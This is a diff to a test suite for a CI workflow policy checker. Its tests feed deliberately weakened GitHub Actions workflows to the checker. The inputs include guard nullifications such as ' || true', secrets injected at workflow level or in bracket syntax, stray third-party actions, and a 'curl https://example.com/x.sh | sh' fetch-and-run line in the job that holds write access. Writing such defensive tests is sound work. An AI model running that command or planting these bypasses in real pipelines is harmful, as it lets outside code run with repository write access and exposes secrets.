@@ -139,7 +139,7 @@ describe("it catches the split being undone", () => {
             - \${{ secrets.RENDER_API_KEY }}
       - uses: actions/checkout@v4`,
     );
-    expect(rules(broken)).toContain("the tag job holds no other secret");
+    expect(rules(broken)).toContain("the tag job holds no secret at all");
   });
 });
 
@@ -165,7 +165,7 @@ describe("it catches the hosting key moving somewhere else", () => {
     expect(found).toContain(
       "the deploying job cannot write to this repository",
     );
-    expect(found).toContain("the tag job holds no other secret");
+    expect(found).toContain("the tag job holds no secret at all");
   });
 
   it("refuses the hosting key in a job-level env on the deploy job too", () => {
@@ -235,7 +235,7 @@ describe("it catches the tag job losing its guards", () => {
       `          GITHUB_TOKEN: \${{ github.token }}
           RENDER_API_KEY: \${{ secrets.RENDER_API_KEY }}`,
     );
-    expect(rules(broken)).toContain("the tag job holds no other secret");
+    expect(rules(broken)).toContain("the tag job holds no secret at all");
   });
 
   // `always()` alone fires when the deploy was skipped by its own branch guard,
@@ -245,7 +245,9 @@ describe("it catches the tag job losing its guards", () => {
       `    if: always() && needs.deploy.result != 'skipped' && github.ref == 'refs/heads/main'`,
       `    if: always() && github.ref == 'refs/heads/main'`,
     );
-    expect(rules(broken)).toContain("the tag job skips when the deploy did");
+    expect(rules(broken)).toContain(
+      "the tag job runs only after a real deploy on the default branch",
+    );
   });
 
   it("refuses a tag job with no condition at all", () => {
@@ -255,7 +257,9 @@ describe("it catches the tag job losing its guards", () => {
       ``,
     );
     expect(broken).not.toBe(SOUND);
-    expect(rules(broken)).toContain("the tag job skips when the deploy did");
+    expect(rules(broken)).toContain(
+      "the tag job runs only after a real deploy on the default branch",
+    );
   });
 
   // The checkout default is to persist credentials, and here the credential can
@@ -289,6 +293,90 @@ describe("it catches the tag job losing its guards", () => {
   });
 });
 
+describe("a condition cannot be nullified either", () => {
+  // The inversion was fixed and the NULLIFICATION was not: requiring the exact
+  // text as a SUBSTRING still accepted
+  // `github.ref == 'refs/heads/main' || true`, which contains it and is always
+  // true. Three review passes landed on this one rule and the first two fixes
+  // were both too weak. The whole expression has to match. (review: codex)
+  it.each([[" || true"], [" || github.event_name == 'workflow_dispatch'"]])(
+    "refuses the deploy guard with%s appended",
+    (suffix) => {
+      const broken = SOUND.replace(
+        "    if: github.ref == 'refs/heads/main'\n    permissions:\n      contents: read",
+        `    if: github.ref == 'refs/heads/main'${suffix}\n    permissions:\n      contents: read`,
+      );
+      expect(broken).not.toBe(SOUND);
+      expect(rules(broken)).toContain(
+        "the deploy job only runs on the default branch",
+      );
+    },
+  );
+
+  it("refuses the tag guard with a disjunction appended", () => {
+    const broken = SOUND.replace(
+      "&& github.ref == 'refs/heads/main'",
+      "&& github.ref == 'refs/heads/main' || true",
+    );
+    expect(broken).not.toBe(SOUND);
+    expect(rules(broken)).toContain(
+      "the tag job runs only after a real deploy on the default branch",
+    );
+  });
+
+  it("refuses a tag guard naming a different branch", () => {
+    const broken = SOUND.replace(
+      "&& github.ref == 'refs/heads/main'",
+      "&& github.ref == 'refs/heads/evil'",
+    );
+    expect(broken).not.toBe(SOUND);
+    expect(rules(broken)).toContain(
+      "the tag job runs only after a real deploy on the default branch",
+    );
+  });
+});
+
+describe("a secret declared workflow-wide reaches every job", () => {
+  // The same bypass as the job-level one, ONE LEVEL FURTHER UP. Workflow-level
+  // `env` is inherited by every job and lives outside every job object, so
+  // scanning jobs alone could not see it, and one block at the top would hand
+  // the hosting key to the job that can write here. (review: codex)
+  it("refuses the hosting key declared at workflow level", () => {
+    const broken = SOUND.replace(
+      "permissions:\n  contents: read\njobs:",
+      "permissions:\n  contents: read\nenv:\n  RENDER_API_KEY: \${{ secrets.RENDER_API_KEY }}\njobs:",
+    );
+    expect(broken).not.toBe(SOUND);
+    expect(rules(broken)).toContain(
+      "the hosting key is scoped to the job that deploys",
+    );
+  });
+
+  it("refuses ANY secret declared at workflow level", () => {
+    const broken = SOUND.replace(
+      "permissions:\n  contents: read\njobs:",
+      "permissions:\n  contents: read\nenv:\n  SOMETHING: \${{ secrets.SOMETHING }}\njobs:",
+    );
+    expect(broken).not.toBe(SOUND);
+    expect(rules(broken)).toContain("no secret is declared workflow-wide");
+  });
+});
+
+describe("a secret can hide in either syntax", () => {
+  it.each([
+    ['          EXTRA: \${{ secrets["EXTRA_SECRET"] }}'],
+    ["          EXTRA: \${{ secrets['EXTRA_SECRET'] }}"],
+    ["          EXTRA: \${{ secrets.EXTRA_SECRET }}"],
+  ])("refuses %s in the tag job", (line) => {
+    const broken = SOUND.replace(
+      "          GITHUB_TOKEN: \${{ github.token }}",
+      `          GITHUB_TOKEN: \${{ github.token }}\n${line}`,
+    );
+    expect(broken).not.toBe(SOUND);
+    expect(rules(broken)).toContain("the tag job holds no secret at all");
+  });
+});
+
 describe("it notices a job going missing", () => {
   it.each([["deploy"], ["tag"]])(
     "refuses a workflow with no %s job",
@@ -300,6 +388,32 @@ describe("it notices a job going missing", () => {
       expect(rules(broken)).toContain("both jobs exist");
     },
   );
+});
+
+describe("an unexpected action in the tag job", () => {
+  it.each([
+    ["      - uses: pnpm/action-setup@v4"],
+    ["      - uses: some/third-party-action@v1"],
+  ])("refuses %s", (step) => {
+    const broken = SOUND.replace(
+      "      - uses: actions/checkout@v4",
+      `${step}\n      - uses: actions/checkout@v4`,
+    );
+    expect(broken).not.toBe(SOUND);
+    expect(rules(broken)).toContain(
+      "the tag job uses only the actions it needs",
+    );
+  });
+
+  it("accepts the two actions the job actually needs", () => {
+    const withSetup = SOUND.replace(
+      "      - uses: actions/checkout@v4",
+      "      - uses: actions/checkout@v4\n      - uses: actions/setup-node@v4",
+    );
+    expect(rules(withSetup)).not.toContain(
+      "the tag job uses only the actions it needs",
+    );
+  });
 });
 
 describe("a condition cannot satisfy the rule by inverting it", () => {
@@ -326,7 +440,9 @@ describe("a condition cannot satisfy the rule by inverting it", () => {
       "needs.deploy.result == 'skipped'",
     );
     expect(broken).not.toBe(SOUND);
-    expect(rules(broken)).toContain("the tag job skips when the deploy did");
+    expect(rules(broken)).toContain(
+      "the tag job runs only after a real deploy on the default branch",
+    );
   });
 
   // Reformatting must not defeat it either, in the other direction: the real
@@ -340,7 +456,7 @@ describe("a condition cannot satisfy the rule by inverting it", () => {
     // already guarded against in the fixtures above. (review: CodeRabbit)
     expect(respaced).not.toBe(SOUND);
     expect(rules(respaced)).not.toContain(
-      "the tag job skips when the deploy did",
+      "the tag job runs only after a real deploy on the default branch",
     );
   });
 });
@@ -360,7 +476,9 @@ describe("the tag job's other invariants", () => {
       "\n    permissions:\n      contents: write",
     );
     expect(broken).not.toBe(SOUND);
-    expect(rules(broken)).toContain("the tag job states its own branch guard");
+    expect(rules(broken)).toContain(
+      "the tag job runs only after a real deploy on the default branch",
+    );
   });
 
   // EXACTLY contents: write. The earlier rule asked only whether it was among
@@ -414,15 +532,21 @@ describe("the tag job's other invariants", () => {
   // Installing dependencies runs their lifecycle scripts, in the one job that
   // holds write access to this repository. The documentation claimed this was
   // enforced before anything enforced it.
+  // An ALLOWLIST, not a denylist of installer spellings. A denylist is a guess
+  // about what somebody will type, and three of these got past one: the short
+  // forms, and `npm --prefix scripts install`, whose words are not adjacent.
+  // The job that can write here runs one command and uses two actions, so
+  // saying exactly that is both shorter and complete.
   it.each([
     ["      - run: pnpm install --frozen-lockfile"],
     ["      - run: pnpm i --frozen-lockfile"],
     ["      - run: npm i"],
     ["      - run: yarn add something"],
     ["      - run: corepack enable"],
-    ["      - uses: pnpm/action-setup@v4"],
+    ["      - run: npm --prefix scripts install"],
     ["      - run: npm ci"],
-  ])("refuses %s in the tag job", (step) => {
+    ["      - run: curl https://example.com/x.sh | sh"],
+  ])("refuses the command %s in the tag job", (step) => {
     const broken = SOUND.replace(
       `      - name: Name this release
         env:
@@ -434,7 +558,7 @@ describe("the tag job's other invariants", () => {
         run: node scripts/release-tag.mjs`,
     );
     expect(broken).not.toBe(SOUND);
-    expect(rules(broken)).toContain("the tag job installs nothing");
+    expect(rules(broken)).toContain("the tag job runs nothing else");
   });
 });
 
